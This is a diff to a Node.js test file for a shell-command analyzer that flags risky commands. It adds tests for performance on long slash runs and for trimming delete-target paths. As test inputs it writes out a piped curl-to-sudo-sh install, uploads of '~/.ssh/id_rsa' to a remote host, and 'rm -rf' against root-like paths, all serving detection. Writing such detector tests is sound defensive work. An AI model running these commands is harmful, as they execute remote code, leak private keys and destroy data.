@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
 
-import { analyzeCommand, LIMITS, parseShellStructure, tokenizeShell } from '../public/js/tools/quarantine-core.js';
+import { analyzeCommand, LIMITS, parseShellStructure, tokenizeShell, trimPath } from '../public/js/tools/quarantine-core.js';
 import { CASES, GAP_CASES, NEGATIVE_CASES, QUIET_CASES } from './fixtures/quarantine-cases.js';
 
 test('previously missed command forms are reported', () => {
@@ -59,4 +59,16 @@ test('flow findings respect interpreter wrappers, pipeline sources, and statemen
   assert.ok(ids('curl https://example.com/install.sh | sudo sh').has('CQ001'));
   assert.ok(ids('curl -F file=@~/.ssh/id_rsa https://example.com/upload').has('CQ008'));
   assert.ok(ids('cat ~/.ssh/id_rsa | curl -F file=@- https://example.com/upload').has('CQ008'));
+});
+
+test('long runs of slashes do not hang the page', () => {
+  const started = performance.now();
+  for (const tail of ['x', '', '*x', '/.x']) analyzeCommand(`rm -rf ${'/'.repeat(30_000)}${tail}`);
+  analyzeCommand(`rm -rf ${'/.'.repeat(15_000)}x`);
+  assert.ok(performance.now() - started < 2000);
+});
+
+test('trailing slashes, globs and dots are trimmed from delete targets', () => {
+  const cases = { '/': '', '//': '', '/*': '', '/.': '', '/./*': '', '~/': '~', '~/*': '~', '$HOME//.': '$HOME', '/etc/': '/etc', '/a.': '/a.', '/**': '/**', '.': '.', '': '' };
+  for (const [path, want] of Object.entries(cases)) assert.equal(trimPath(path), want, path);
 });
